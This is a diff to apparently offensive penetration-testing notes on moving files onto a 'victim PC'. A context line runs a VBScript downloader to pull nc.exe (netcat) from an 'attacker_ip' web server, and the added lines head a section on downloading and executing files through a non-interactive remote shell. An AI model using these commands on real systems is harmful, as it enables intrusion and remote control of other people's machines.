@@ -32,3 +32,7 @@ To create wget.ws in victim PC
 ## In victim PC
 To run wget.vbs to download file from attacker's web server
 * cscript wget.vbs http://attacker_ip/nc.exe nc.exe
+
+## Copy and paste to non-interactive remote shell
+* To copy content of the above file in a non-interactive remote shell 
+* To execute and download a file
